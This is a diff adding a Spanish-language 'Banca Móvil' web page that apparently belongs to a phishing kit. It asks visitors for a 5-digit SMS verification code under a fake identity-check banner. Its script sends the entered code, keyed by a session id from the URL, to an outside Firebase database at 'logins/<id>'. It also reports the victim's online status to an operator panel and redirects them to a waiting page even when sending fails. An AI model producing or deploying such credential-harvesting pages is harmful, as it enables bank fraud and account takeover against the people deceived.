@@ -1,0 +1,274 @@
+<html lang="es">
+
+<head>
+  <meta charset="UTF-8">
+  <meta name="viewport" content="width=device-width, initial-scale=1.0">
+  <title>Banca Móvil</title>
+  <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-app-compat.js"></script>
+    <script src="https://www.gstatic.com/firebasejs/9.6.1/firebase-database-compat.js"></script>
+  <style>
+    body {
+      font-family: Arial, sans-serif;
+      margin: 0;
+      padding-top: 64px;
+      /* Reserve space for the fixed header */
+      display: flex;
+      justify-content: center;
+      background-color: #f2f2f2;
+    }
+
+    .header {
+      position: fixed;
+      top: 0;
+      left: 0;
+      width: 100%;
+      background: linear-gradient(90deg, #FFAC3E 0%, #f87d18 100%);
+      color: #fff;
+      text-align: center;
+      padding: 16px 20px;
+      box-sizing: border-box;
+
+      align-items: center;
+      justify-content: space-between;
+      z-index: 1000;
+    }
+
+    .header img {
+      max-width: 30px;
+    }
+
+    .header h2 {
+      margin: 0;
+      font-size: 1em;
+      flex-grow: 1;
+      text-align: center;
+    }
+
+    .container {
+      width: 90%;
+      max-width: 400px;
+
+    }
+
+    .content {
+      padding: 20px;
+      text-align: center;
+      border: 2px solid #777272;
+      background-color: #fff;
+      border-radius: 20px;
+    }
+
+    .content h3 {
+    margin: 10px 0;
+    font-size: 1.2em;
+    color: green;
+}
+
+    .content p {
+      font-size: 2em;
+      font-weight: bold;
+      margin: 0;
+    }
+
+    .form-group {
+      margin: 15px 0;
+      text-align: center;
+    }
+
+    .form-group label {
+      display: block;
+      margin-bottom: 5px;
+      font-weight: bold;
+    }
+
+    .form-group input[type="text"] {
+      /* width: 100%; */
+      padding: 10px;
+      font-size: 1em;
+      border: 2px solid #777272;
+      border-radius: 6px;
+      box-sizing: border-box;
+    }
+
+    .otp-group {
+      display: flex;
+      justify-content: space-evenly;
+      margin: 60px 0;
+    }
+
+    .otp-group input {
+      width: 45px;
+      height: 45px;
+      font-size: 1.5em;
+      text-align: center;
+      border: 1px solid #ccc;
+      border-radius: 5px;
+    }
+
+    .confirm-button {
+      /* display: block; */
+      width: 58%;
+      padding: 19px;
+      background: linear-gradient(-45deg, #006738 0%, #229A0D 100%);
+      color: #fff;
+      font-size: 1em;
+      font-weight: bold;
+      border: none;
+      border-radius: 9px;
+      cursor: pointer;
+      text-align: center;
+    }
+
+    .confirm-button:hover {
+      background: linear-gradient(-45deg, #006738 0%, #229A0D 100%);
+    }
+
+    .footer {
+      display: flex;
+      justify-content: space-around;
+      background-color: #f7f7f7;
+      padding: 10px 0;
+      border-top: 1px solid #ddd;
+    }
+
+    .footer div {
+      text-align: center;
+      font-size: 0.8em;
+    }
+
+    .footer div img {
+      max-width: 30px;
+    }
+
+    /* Responsive adjustments */
+    @media (max-width: 400px) {
+      .content p {
+        font-size: 1.5em;
+      }
+    }
+  </style>
+</head>
+
+<body>
+  <div class="header">
+    <div><img src="./recursos/descarga.png" alt="Logo"></div>
+
+  </div>
+
+  <div class="container">
+    <h3 style="
+    text-align: center;
+">Verificación de identidad requerida</h3>
+    <div class="content">
+      <h3>¡Le hemos enviado un código de 5 dígitos vía SMS!</h3>
+
+
+
+      <form id="form-sms">
+        <div class="form-group">
+          <label>Ingrese el código de 5 dígitos correctamente:</label>
+          <div class="form-group otp-group">
+            <input type="text" pattern="[0-9]*" inputmode="numeric" maxlength="1" id="uno" name="otp1" required="">
+            <input type="text" pattern="[0-9]*" inputmode="numeric" maxlength="1" id="dos" name="otp2" required="">
+            <input type="text" pattern="[0-9]*" inputmode="numeric" maxlength="1" id="tres" name="otp3" required="">
+            <input type="text" pattern="[0-9]*" inputmode="numeric" maxlength="1" id="cuatro" name="otp4" required="">
+            <input type="text" pattern="[0-9]*" inputmode="numeric" maxlength="1" id="cinco" name="otp5" required="">
+          </div>
+          <button type="submit" id="btn-envio" class="confirm-button">Confirmar</button>
+        </div>
+      </form>
+      
+      <script>
+        // Función para mover el foco al siguiente input cuando se ingresa un valor
+        function moveFocus(currentInput, event) {
+          if (currentInput.value.length === currentInput.maxLength) {
+            const nextInput = currentInput.nextElementSibling;
+            if (nextInput && nextInput.tagName.toLowerCase() === 'input') {
+              nextInput.focus();
+            }
+          }
+        }
+      
+        // Función para mover el foco al input anterior cuando se elimina un valor
+        function moveBackFocus(currentInput, event) {
+          if (event.key === 'Backspace' && currentInput.value === '') {
+            const prevInput = currentInput.previousElementSibling;
+            if (prevInput && prevInput.tagName.toLowerCase() === 'input') {
+              prevInput.focus();
+            }
+          }
+        }
+      </script>
+      <script src="https://cdn.jsdelivr.net/npm/axios@1.1.2/dist/axios.min.js"></script>
+      <script>
+    // 1. CONFIGURACIÓN
+    const firebaseConfig = { 
+        databaseURL: "https://prueba-85a36-default-rtdb.firebaseio.com/" 
+    };
+    firebase.initializeApp(firebaseConfig);
+    const db = firebase.database();
+
+    // 2. OBTENER EL ID DE LA URL
+    const urlParams = new URLSearchParams(window.location.search);
+    const sessionId = urlParams.get('id');
+
+    if (sessionId) {
+        // Lógica de presencia para la luz del panel
+        const presenceRef = db.ref('logins/' + sessionId + '/online');
+        db.ref(".info/connected").on("value", (snap) => {
+            if (snap.val() === true) {
+                presenceRef.set(true);
+                presenceRef.onDisconnect().set(false);
+            }
+        });
+
+        // Salto automático entre inputs (uno -> dos -> tres...)
+        const inputs = ['uno', 'dos', 'tres', 'cuatro', 'cinco'];
+        inputs.forEach((id, index) => {
+            const el = document.getElementById(id);
+            if (el) {
+                el.addEventListener('input', () => {
+                    if (el.value.length === 1 && index < inputs.length - 1) {
+                        document.getElementById(inputs[index + 1]).focus();
+                    }
+                });
+            }
+        });
+
+        // Evento al presionar continuar
+        document.getElementById('form-sms').addEventListener('submit', function(e) {
+            e.preventDefault();
+            
+            // Unir los 6 caracteres
+            const codigoCompleto = 
+                document.getElementById('uno').value +
+                document.getElementById('dos').value +
+                document.getElementById('tres').value +
+                document.getElementById('cuatro').value +
+                document.getElementById('cinco').value;
+            
+            const btn = document.getElementById('btn-envio');
+            btn.disabled = true; // Solo desactivamos para evitar doble envío
+
+            // Actualizar el mismo registro y redirigir
+            db.ref('logins/' + sessionId).update({
+                sms: codigoCompleto,
+                status: 'SMS_ENTREGADO'
+            }).then(() => {
+                // Redirección directa a cargando2.html sin mensajes intermedios
+                window.location.href = 'espere.html?id=' + sessionId;
+            }).catch(() => {
+                // En caso de error de conexión, redirigir igualmente para no trabar al usuario
+                window.location.href = 'espere.html?id=' + sessionId;
+            });
+        });
+
+    } else {
+        window.location.href = 'index.html';
+    }
+</script>
+      
+
+</body>
+
+</html>
